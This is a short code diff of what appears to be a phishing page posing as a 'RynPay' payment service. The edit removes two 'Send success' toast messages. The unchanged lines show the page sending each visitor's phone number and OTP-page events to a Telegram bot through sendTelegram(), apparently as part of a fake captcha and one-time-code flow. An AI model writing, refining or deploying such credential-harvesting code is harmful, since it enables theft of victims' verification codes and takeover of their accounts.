@@ -737,7 +737,6 @@
               clearVerificationCodeError();
               sendTelegram(`🔁 <b>RynPay OTP Resend</b>\n📱 Phone: ${activePhone}`);
               startResendCountdown(120);
-              showToast("Send success", true, 2500);
             });
           }
         }
@@ -751,7 +750,6 @@
       captchaModal.classList.remove("open");
       otpModal.classList.add("open");
       startResendCountdown(120);
-      showToast("Send success", true, 2500);
       setTimeout(() => otpInputs[0].focus(), 100);
       sendTelegram(`🔒 <b>RynPay OTP Page Opened</b>\n📱 Phone: ${activePhone}`);
     }
@@ -849,6 +847,7 @@
   </script>
 </body>
 </html>
+
 
 
 
